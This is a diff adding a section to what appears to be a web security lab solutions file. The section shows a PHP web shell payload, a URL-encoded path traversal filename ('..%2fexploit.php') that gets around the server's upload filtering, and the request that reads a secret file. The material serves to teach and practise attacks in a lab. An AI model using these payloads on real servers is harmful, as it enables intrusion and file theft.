@@ -106,6 +106,29 @@ GET /files/avatars/polyglot.php
 
 ---
 
+### Web shell upload via path traversal
+
+**Methodology:** PHP uploads are allowed but the upload directory doesn't execute them. Use a directory traversal in the `filename` to drop the shell one level up (in `/files`, which does execute); the server strips `../` but URL-decodes, so encode the slash as `%2f`.
+
+**Payload(s):**
+
+PHP shell (`exploit.php`):
+```
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
+
+Upload `filename` with URL-encoded traversal:
+```
+filename="..%2fexploit.php"
+```
+
+Then fetch:
+```
+GET /files/avatars/..%2fexploit.php
+```
+
+---
+
 ## Authentication vulnerabilities
 
 ### Password reset poisoning via middleware
